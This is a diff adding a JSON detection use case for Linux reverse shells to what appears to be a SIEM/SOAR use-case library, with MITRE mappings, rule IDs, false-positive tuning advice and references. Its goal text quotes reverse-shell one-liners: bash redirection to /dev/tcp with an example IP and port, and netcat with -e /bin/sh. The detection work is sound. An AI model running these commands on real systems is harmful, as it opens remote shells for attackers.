@@ -1,0 +1,68 @@
+{
+  "kind": "SecurityGoal",
+  "id": "goal-end-lnx-001",
+  "name": "Reverse Shell via Bash, Python, or Netcat",
+  "spec": {
+    "title": "Reverse Shell via Bash, Python, or Netcat",
+    "goal": "Reverse shells are a common technique used by attackers who have achieved initial code execution on a Linux system to establish an interactive command-and-control channel back to attacker infrastructure. This use case detects reverse shell patterns including bash redirection to /dev/tcp (e.g., bash -i >& /dev/tcp/10.0.0.1/4444 0>&1), netcat with the -e flag to execute a shell upon connection (nc -e /bin/sh), and Python one-liners using socket.connect() combined with os.dup2() to duplicate file descriptors. Detection relies on auditd EXECVE syscall records and syslog process records capturing command-line arguments that exhibit these patterns.",
+    "domain": "endpoint",
+    "severity": "critical",
+    "mitre": [
+      "T1059.004",
+      "T1071.001"
+    ],
+    "platforms": [
+      "Linux"
+    ],
+    "dataSources": [
+      "Linux auditd",
+      "Linux syslog"
+    ],
+    "tables": [
+      "warsoc_endpoint_security.edr_process_events"
+    ],
+    "rules": [
+      "escu-f324bc06-8436-4606-8882-0a8fb480b719",
+      "sigma-4e25af4b-246d-44ea-8563-e42aacab006b",
+      "sigma-7f734ed0-4f47-46c0-837f-6ee62505abd9"
+    ],
+    "falsePositives": "Network testing tools such as nmap, netcat in listen mode (nc -l), and Python socket scripts used by developers or security engineers may partially match these patterns. Tune by requiring the full reverse shell pattern (both -e flag and a shell binary argument for netcat, or the socket.connect() with os.dup2() combination for Python) rather than triggering on individual flags alone. Alert suppression based on known authorized security testing hosts or CI/CD pipeline agents may reduce noise. Examine the destination IP against threat intelligence feeds to contextualize findings.",
+    "references": [
+      {
+        "title": "MITRE ATT&CK: Command and Scripting Interpreter: Unix Shell",
+        "url": "https://attack.mitre.org/techniques/T1059/004/"
+      },
+      {
+        "title": "MITRE ATT&CK: Application Layer Protocol: Web Protocols",
+        "url": "https://attack.mitre.org/techniques/T1071/001/"
+      },
+      {
+        "title": "PayloadsAllTheThings: Reverse Shell Cheatsheet",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md"
+      },
+      {
+        "title": "Linux auditd man page",
+        "url": "https://linux.die.net/man/8/auditd"
+      },
+      {
+        "title": "Red Hat: Introduction to the Linux Audit System",
+        "url": "https://www.redhat.com/sysadmin/linux-audit-system"
+      }
+    ],
+    "tags": [
+      "reverse-shell",
+      "bash",
+      "python",
+      "netcat",
+      "linux",
+      "command-and-control",
+      "t1059",
+      "ta0011"
+    ],
+    "source": {
+      "name": "SIEM/SOAR Use Case Library",
+      "id": "UC-END-LNX-001",
+      "license": "Apache-2.0"
+    }
+  }
+}
